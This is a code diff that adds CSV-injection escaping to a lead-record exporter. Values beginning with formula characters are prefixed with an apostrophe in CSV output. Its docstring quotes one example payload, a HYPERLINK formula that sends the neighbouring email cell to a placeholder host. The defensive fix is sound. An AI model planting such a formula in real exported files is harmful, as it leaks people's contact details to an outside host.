@@ -182,6 +182,29 @@ def lead_records() -> Iterable[dict]:
 
 # ── serialisation ────────────────────────────────────────────────
 
+#: A cell starting with one of these is read as a formula by Excel, Sheets and LibreOffice.
+_FORMULA_LEADS = ("=", "+", "-", "@", "\t", "\r")
+
+
+def _csv_safe(value):
+    """*value* as a spreadsheet shows it as text, never runs it.
+
+    Every text column is someone else's writing — a job title, a company page's name, a
+    model's reason — and the file is opened in spreadsheets as well as imported by
+    sequencers. A title of ``=HYPERLINK("https://x/?"&A2, "…")`` would otherwise send
+    the next column (the email) to that host when the operator opens the file. The
+    leading ``'`` is the spreadsheets' own "this is text" mark (OWASP's CSV-injection
+    advice). Only the CSV projection is touched: the JSON record stays verbatim.
+    """
+    if isinstance(value, str) and value.startswith(_FORMULA_LEADS):
+        return "'" + value
+    return value
+
+
+def _csv_row(record: dict) -> dict:
+    return {key: _csv_safe(value) for key, value in record.items() if key in RECORD_FIELDS}
+
+
 def write_csv(records: Iterable[dict], stream: IO[str]) -> int:
     """Write records as CSV with a header row, projected to ``RECORD_FIELDS``.
 
@@ -196,7 +219,7 @@ def write_csv(records: Iterable[dict], stream: IO[str]) -> int:
     writer.writeheader()
     count = 0
     for record in records:
-        writer.writerow(record)
+        writer.writerow(_csv_row(record))
         count += 1
     return count
 
@@ -248,7 +271,7 @@ class IncrementalWriter:
                 self._csv_writer = csv.DictWriter(
                     self._stream, fieldnames=list(RECORD_FIELDS), extrasaction="ignore")
                 self._csv_writer.writeheader()
-            self._csv_writer.writerow(record)
+            self._csv_writer.writerow(_csv_row(record))
         self._stream.flush()
         self.count += 1
 
